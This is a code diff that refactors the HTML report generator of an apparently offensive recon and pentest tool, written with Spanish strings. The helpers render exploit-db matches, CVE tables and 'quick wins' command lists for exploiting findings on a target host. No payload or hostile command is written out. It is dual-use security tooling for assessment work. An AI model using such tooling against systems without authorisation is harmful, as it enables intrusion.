-        rows_v.sort(key=lambda v: min(EXPLOIT_SEV_ORDER.get(e["sev"], 9) for e in v["exploits"]))
-        blocks = []
-        for v in rows_v:
-            pstr = ",".join(map(str, v["ports"]))
-            exps = sorted(v["exploits"], key=lambda e: EXPLOIT_SEV_ORDER.get(e["sev"], 9))
-            _erows = []
-            for e in exps[:8]:
-                _cve = f' <span class="miss">{_h(e["codes"])}</span>' if e.get("codes") else ""   # #32: CVE/MSB
-                _ver = ' <span class="svc-open">✓ verificado</span>' if e.get("verified") else ""  # #33
-                _erows.append(f'<tr><td><span class="badge {e["sev"]}">{e["sev"].upper()}</span></td>'
-                              f'<td class="p">EDB-{_h(e["edb"])}</td><td>{_h(e["title"])}{_cve}{_ver}</td>'
-                              f'<td class="miss">{_h(e["platform"])}</td></tr>')
-            trs = "".join(_erows)
-            more = (f'<p class="miss">… y {len(exps) - 8} más (ruido por coincidencia de versión; '
-                    f'<code>searchsploit -x EDB-ID</code> para ver cada uno)</p>'
-                    if len(exps) > 8 else "")
-            blocks.append(
-                f'<h3>{_h(v["product"])} {_h(v["version"])} '
-                f'<span class="miss">({pstr} · término: {_h(v["term"])})</span></h3>'
-                f'<table><tr><th>Criticidad</th><th>EDB-ID</th><th>Título</th><th>Plataforma</th></tr>'
-                f'{trs}</table>{more}')
-        # Cuenta EDB-IDs DISTINTOS, no apariciones por-producto: searchsploit casa por título+ruta,
-        # así que un mismo EDB-ID puede listarse bajo varios términos de producto y la pill/TOC
-        # sobre-contaban (#4). Puede haber un EDB sin id ('') → se cuenta por (edb o título).
-        n = len({(e.get("edb") or e.get("title")) for v in rows_v for e in v["exploits"]})
-        vuln_html = (
-            '<details class="proto" id="sec-vulns"><summary>Exploits conocidos (searchsploit) '
-            f'<span class="pill">{n}</span></summary><div class="body">'
-            '<p class="miss">Coincidencias por versión en exploit-db (offline). La criticidad es una '
-            '<b>estimación por tipo/título</b> (remote→crítica, privesc→alta, DoS→baja…), <b>no un CVSS oficial</b>. '
-            'El match por versión da falsos positivos — verifica cada uno con '
-            '<code>searchsploit -x EDB-ID</code> y adáptalo antes de usarlo.</p>'
-            f'{"".join(blocks)}</div></details>')
+    if not rows_v:
+        return "", 0
+    rows_v.sort(key=lambda v: min(EXPLOIT_SEV_ORDER.get(e["sev"], 9) for e in v["exploits"]))
+    blocks = []
+    for v in rows_v:
+        pstr = ",".join(map(str, v["ports"]))
+        exps = sorted(v["exploits"], key=lambda e: EXPLOIT_SEV_ORDER.get(e["sev"], 9))
+        _erows = []
+        for e in exps[:8]:
+            _cve = f' <span class="miss">{_h(e["codes"])}</span>' if e.get("codes") else ""   # #32: CVE/MSB
+            _ver = ' <span class="svc-open">✓ verificado</span>' if e.get("verified") else ""  # #33
+            _erows.append(f'<tr><td><span class="badge {e["sev"]}">{e["sev"].upper()}</span></td>'
+                          f'<td class="p">EDB-{_h(e["edb"])}</td><td>{_h(e["title"])}{_cve}{_ver}</td>'
+                          f'<td class="miss">{_h(e["platform"])}</td></tr>')
+        trs = "".join(_erows)
+        more = (f'<p class="miss">… y {len(exps) - 8} más (ruido por coincidencia de versión; '
+                f'<code>searchsploit -x EDB-ID</code> para ver cada uno)</p>'
+                if len(exps) > 8 else "")
+        blocks.append(
+            f'<h3>{_h(v["product"])} {_h(v["version"])} '
+            f'<span class="miss">({pstr} · término: {_h(v["term"])})</span></h3>'
+            f'<table><tr><th>Criticidad</th><th>EDB-ID</th><th>Título</th><th>Plataforma</th></tr>'
+            f'{trs}</table>{more}')
+    # Cuenta EDB-IDs DISTINTOS, no apariciones por-producto: searchsploit casa por título+ruta,
+    # así que un mismo EDB-ID puede listarse bajo varios términos de producto y la pill/TOC
+    # sobre-contaban (#4). Puede haber un EDB sin id ('') → se cuenta por (edb o título).
+    n = len({(e.get("edb") or e.get("title")) for v in rows_v for e in v["exploits"]})
+    vuln_html = (
+        '<details class="proto" id="sec-vulns"><summary>Exploits conocidos (searchsploit) '
+        f'<span class="pill">{n}</span></summary><div class="body">'
+        '<p class="miss">Coincidencias por versión en exploit-db (offline). La criticidad es una '
+        '<b>estimación por tipo/título</b> (remote→crítica, privesc→alta, DoS→baja…), <b>no un CVSS oficial</b>. '
+        'El match por versión da falsos positivos — verifica cada uno con '
+        '<code>searchsploit -x EDB-ID</code> y adáptalo antes de usarlo.</p>'
+        f'{"".join(blocks)}</div></details>')
+    return vuln_html, n
 
-    cve_html = ""
+
+def _html_cve_block(cves):
     rows_c = [v for v in (cves or []) if v["cves"]]
-    if rows_c:
-        rows_c.sort(key=lambda v: min(SEV_ORDER.get(c["sev"], 9) for c in v["cves"]))
-        _statuslbl = {"en_rango": "en rango", "sin_verificar": "sin verificar"}
-        blocks_c = []
-        for v in rows_c:
-            pstr = ",".join(map(str, v["ports"]))
-            shown = [c for c in v["cves"] if c["status"] != "fuera_de_rango"][:10]
-            dropped = len(v["cves"]) - len(shown)
-            _crows = []
-            for c in shown:
-                _score = f' CVSS {c["score"]}' if c.get("score") is not None else ""
-                _crows.append(f'<tr><td><span class="badge {c["sev"]}">{c["sev"].upper()}</span></td>'
-                              f'<td class="p">{_h(c["id"])}</td><td>{_h(c["desc"][:200])}</td>'
-                              f'<td class="miss">{_h(_statuslbl.get(c["status"], c["status"]))}{_score}</td></tr>')
-            more_c = (f'<p class="miss">… y {dropped} más fuera de rango de versión (no se listan)</p>'
-                      if dropped else "")
-            blocks_c.append(
-                f'<h3>{_h(v["product"])} {_h(v["version"])} '
-                f'<span class="miss">({pstr} · término: {_h(v["term"])})</span></h3>'
-                f'<table><tr><th>Severidad</th><th>CVE</th><th>Descripción</th><th>Estado</th></tr>'
-                f'{"".join(_crows)}</table>{more_c}')
-        n_c = len({c["id"] for v in rows_c for c in v["cves"] if c["status"] != "fuera_de_rango"})
-        cve_html = (
-            '<details class="proto" id="sec-cves"><summary>CVEs conocidos (NVD) '
-            f'<span class="pill">{n_c}</span></summary><div class="body">'
-            "<p class=\"miss\">Severidad = CVSS oficial de NVD (no una estimación por título, a diferencia "
-            "de la tabla de exploits de arriba). 'en rango'/'fuera de rango' sale de los datos de CPE del "
-            "propio CVE contra la versión que detectó nmap; 'sin verificar' = NVD no acotó versión, revisa "
-            "a mano. Búsqueda por texto (keywordSearch) — hay falsos negativos.</p>"
-            f'{"".join(blocks_c)}</div></details>')
+    if not rows_c:
+        return "", 0
+    rows_c.sort(key=lambda v: min(SEV_ORDER.get(c["sev"], 9) for c in v["cves"]))
+    _statuslbl = {"en_rango": "en rango", "sin_verificar": "sin verificar"}
+    blocks_c = []
+    for v in rows_c:
+        pstr = ",".join(map(str, v["ports"]))
+        shown = [c for c in v["cves"] if c["status"] != "fuera_de_rango"][:10]
+        dropped = len(v["cves"]) - len(shown)
+        _crows = []
+        for c in shown:
+            _score = f' CVSS {c["score"]}' if c.get("score") is not None else ""
+            _crows.append(f'<tr><td><span class="badge {c["sev"]}">{c["sev"].upper()}</span></td>'
+                          f'<td class="p">{_h(c["id"])}</td><td>{_h(c["desc"][:200])}</td>'
+                          f'<td class="miss">{_h(_statuslbl.get(c["status"], c["status"]))}{_score}</td></tr>')
+        more_c = (f'<p class="miss">… y {dropped} más fuera de rango de versión (no se listan)</p>'
+                  if dropped else "")
+        blocks_c.append(
+            f'<h3>{_h(v["product"])} {_h(v["version"])} '
+            f'<span class="miss">({pstr} · término: {_h(v["term"])})</span></h3>'
+            f'<table><tr><th>Severidad</th><th>CVE</th><th>Descripción</th><th>Estado</th></tr>'
+            f'{"".join(_crows)}</table>{more_c}')
+    n_c = len({c["id"] for v in rows_c for c in v["cves"] if c["status"] != "fuera_de_rango"})
+    cve_html = (
+        '<details class="proto" id="sec-cves"><summary>CVEs conocidos (NVD) '
+        f'<span class="pill">{n_c}</span></summary><div class="body">'
+        "<p class=\"miss\">Severidad = CVSS oficial de NVD (no una estimación por título, a diferencia "
+        "de la tabla de exploits de arriba). 'en rango'/'fuera de rango' sale de los datos de CPE del "
+        "propio CVE contra la versión que detectó nmap; 'sin verificar' = NVD no acotó versión, revisa "
+        "a mano. Búsqueda por texto (keywordSearch) — hay falsos negativos.</p>"
+        f'{"".join(blocks_c)}</div></details>')
+    return cve_html, n_c
 
+
+def _html_header_meta(ip, domains, extra_domain):
     hostbar = ""
     names = sorted(set(domains) | ({extra_domain} if extra_domain else set()))
     if names:
@@ -20178,7 +20265,10 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     ad_domain_disp = next((d for d in names if base_domain(d) == d), None)
     title_extra = f" ({_h(hostname_disp)})" if hostname_disp and hostname_disp != ad_domain_disp else ""
     sub_domain = f" · dominio {_h(ad_domain_disp)}" if ad_domain_disp else ""
+    return hostbar, title_extra, sub_domain
 
+
+def _html_prelim_banner(preliminary, no_fuzz):
     # Informe preliminar: se escribe antes de que footprint/creds (y, si toca, el fuzzing)
     # hayan terminado. Un meta-refresh recarga la página sola hasta que el informe final
     # (sin refresh) la sustituye. El TEXTO del aviso varía según si el fuzzing va a correr
@@ -20205,48 +20295,57 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
             '</div></div>')
     else:
         prelim_banner = ""
+    _prelim_txt = ((" · preliminar (recon en curso)" if no_fuzz else " · preliminar (fuzzing en curso)")
+                   if preliminary else "")
+    return refresh_meta, prelim_banner, _prelim_txt
 
+
+def _html_quick_wins(footprints, vulns):
     wins = quick_wins(footprints, vulns)
-    qw_html = ""
-    if wins:
-        items = []
-        for w in wins[:12]:
-            cmds = "".join(f'<div class="cmd">$ {_h(c)}{_copy_btn(c)}</div>' for c in w["cmds"][:2])
-            tip_html = f'<div class="tip">💡 {_h(w["tip"])}</div>' if w.get("tip") else ""
-            # #35: marca si el comando es DIRIGIDO (explota este hallazgo) o GENÉRICO (pasos del
-            # protocolo — revisa que apliquen). Solo cuando hay comando que calificar.
-            _lbl = ""
-            if w["cmds"]:
-                _lbl = (' <span class="dirigido">·dirigido</span>' if w.get("targeted")
-                        else ' <span class="generico">·genérico</span>')
-            items.append(f'<div class="f sev-{w["sev"]}" data-sev="{w["sev"]}">'
-                         f'<span class="badge {w["sev"]}">{w["sev"].upper()}</span>'
-                         f'<div class="ftext"><div>{_h(w["title"])}{_lbl}</div>{cmds}{tip_html}</div></div>')
-        _qw_more = (f'<div class="f" style="opacity:.7;grid-template-columns:1fr">… y {len(wins) - 12} más '
-                    '(ver la sección de Hallazgos más abajo)</div>' if len(wins) > 12 else '')
-        qw_html = ('<h2 class="sec"><span class="star">★</span>Quick wins '
-                   f'<span class="ct">({len(wins)})</span></h2>'
-                   '<div class="findings">' + "".join(items) + _qw_more + '</div>')
+    if not wins:
+        return ""
+    items = []
+    for w in wins[:12]:
+        cmds = "".join(f'<div class="cmd">$ {_h(c)}{_copy_btn(c)}</div>' for c in w["cmds"][:2])
+        tip_html = f'<div class="tip">💡 {_h(w["tip"])}</div>' if w.get("tip") else ""
+        # #35: marca si el comando es DIRIGIDO (explota este hallazgo) o GENÉRICO (pasos del
+        # protocolo — revisa que apliquen). Solo cuando hay comando que calificar.
+        _lbl = ""
+        if w["cmds"]:
+            _lbl = (' <span class="dirigido">·dirigido</span>' if w.get("targeted")
+                    else ' <span class="generico">·genérico</span>')
+        items.append(f'<div class="f sev-{w["sev"]}" data-sev="{w["sev"]}">'
+                     f'<span class="badge {w["sev"]}">{w["sev"].upper()}</span>'
+                     f'<div class="ftext"><div>{_h(w["title"])}{_lbl}</div>{cmds}{tip_html}</div></div>')
+    _qw_more = (f'<div class="f" style="opacity:.7;grid-template-columns:1fr">… y {len(wins) - 12} más '
+                '(ver la sección de Hallazgos más abajo)</div>' if len(wins) > 12 else '')
+    return ('<h2 class="sec"><span class="star">★</span>Quick wins '
+           f'<span class="ct">({len(wins)})</span></h2>'
+           '<div class="findings">' + "".join(items) + _qw_more + '</div>')
 
+
+def _html_toc(n_ports, fp_toc, vuln_html, n_edb, cve_html, n_c, web_html, host_html, n_host):
     # Índice (#9): enlaces de salto a cada sección. Orden visual: puertos → protocolos
     # footprinted → exploits → fuzzing → scripts de host. El JS abre el <details> destino
     # (esté colapsado o no) y hace scroll suave hasta él.
-    toc = [("sec-ports", "Puertos", len(services))] + fp_toc
+    toc = [("sec-ports", "Puertos", n_ports)] + fp_toc
     if vuln_html:
-        toc.append(("sec-vulns", "Exploits (EDB)", len({(e.get("edb") or e.get("title")) for v in rows_v for e in v["exploits"]})))
+        toc.append(("sec-vulns", "Exploits (EDB)", n_edb))
     if cve_html:
         toc.append(("sec-cves", "CVEs (NVD)", n_c))
     if web_html:
         toc.append(("sec-web", "Fuzzing web/vhosts", None))
     if host_html:
-        toc.append(("sec-host", "Scripts NSE host", len(host)))
+        toc.append(("sec-host", "Scripts NSE host", n_host))
     toc_links = "".join(
         f'<a href="#{sid}">{_h(label)}'
         + (f'<span class="n">{cnt}</span>' if cnt else "")
         + "</a>"
         for sid, label, cnt in toc)
-    nav_html = f'<nav class="toc"><span class="lbl">Ir a:</span>{toc_links}</nav>' if len(toc) > 1 else ""
+    return f'<nav class="toc"><span class="lbl">Ir a:</span>{toc_links}</nav>' if len(toc) > 1 else ""
 
+
+def _html_appendices(all_findings):
     _mitre = _mitre_tags(all_findings)
     if _mitre:
         _rows_m = "".join(
@@ -20297,24 +20396,25 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
                        f'{"".join(_acl_blocks)}</div></details>')
     else:
         aclref_html = ""
+    return mitre_html, method_html, adcs_html, aclref_html
 
-    _prelim_txt = ((" · preliminar (recon en curso)" if no_fuzz else " · preliminar (fuzzing en curso)")
-                   if preliminary else "")
-    legend_html = (
-        '<div class="legend">'
-        '<span class="grp"><span class="glbl">severidad</span>'
-        '<span class="it"><span class="sw" style="background:var(--crit)"></span>crítica</span>'
-        '<span class="it"><span class="sw" style="background:var(--high)"></span>alta</span>'
-        '<span class="it"><span class="sw" style="background:var(--med)"></span>media</span>'
-        '<span class="it"><span class="sw" style="background:var(--info)"></span>info</span></span>'
-        '<span class="grp"><span class="glbl">confianza</span>'
-        '<span class="it"><span class="conf c-confirmado">CONFIRMADO</span> observado</span>'
-        '<span class="it"><span class="conf c-inferido">INFERIDO</span> deducido</span>'
-        '<span class="it"><span class="conf c-heuristico">HEURÍSTICO</span> a validar</span></span>'
-        '<span class="grp"><span class="glbl">comando</span>'
-        '<span class="it"><span class="dirigido">·dirigido</span> explota el hallazgo</span>'
-        '<span class="it"><span class="generico">·genérico</span> paso del protocolo</span></span>'
-        '</div>')
+
+def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts, extra_domain, when,
+               preliminary=False, no_fuzz=False, cves=None):
+    all_findings = _all_findings(services, host, footprints, vulns)
+    sev_bar_html, n_actionable, actionable_html, context_html = _html_actionable_block(all_findings)
+    cards_html, _bandcol, _pt = _html_cards(services, footprints, all_findings)
+    ports_tbl = _html_ports_table(services)
+    fp_html, fp_toc = _html_footprint_sections(footprints)
+    host_html = _html_host_scripts(host)
+    web_html = _html_web_fuzzing(web_hits, vhosts)
+    vuln_html, n_edb = _html_vuln_block(vulns)
+    cve_html, n_c = _html_cve_block(cves)
+    hostbar, title_extra, sub_domain = _html_header_meta(ip, domains, extra_domain)
+    refresh_meta, prelim_banner, _prelim_txt = _html_prelim_banner(preliminary, no_fuzz)
+    qw_html = _html_quick_wins(footprints, vulns)
+    nav_html = _html_toc(len(services), fp_toc, vuln_html, n_edb, cve_html, n_c, web_html, host_html, len(host))
+    mitre_html, method_html, adcs_html, aclref_html = _html_appendices(all_findings)
     return f"""<!DOCTYPE html>
 <html lang="es"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">{refresh_meta}
@@ -20328,12 +20428,12 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
 <div class="wrap">
   <div class="cards">{cards_html}</div>
   {hostbar}
-  {legend_html}
+  {HTML_LEGEND}
   {prelim_banner}
   {qw_html}
-  <h2 class="sec"><span class="star">★</span>Hallazgos accionables <span class="ct">({len(actionable)})</span></h2>
+  <h2 class="sec"><span class="star">★</span>Hallazgos accionables <span class="ct">({n_actionable})</span></h2>
   {sev_bar_html}
-  {_html_findings_block(actionable) or '<p class="miss">Sin hallazgos críticos ni altos — mira «Contexto» más abajo.</p>'}
+  {actionable_html}
   {context_html}
   {nav_html}
   <div class="controls"><div class="toolbar">
@@ -20344,7 +20444,7 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
   </div></div>
   <details open id="sec-ports"><summary>Puertos y servicios <span class="pill">{len(services)}</span></summary>
     <div class="body">{ports_tbl}</div></details>
-  {"".join(fp_html)}
+  {fp_html}
   {vuln_html}
   {cve_html}
   {web_html}
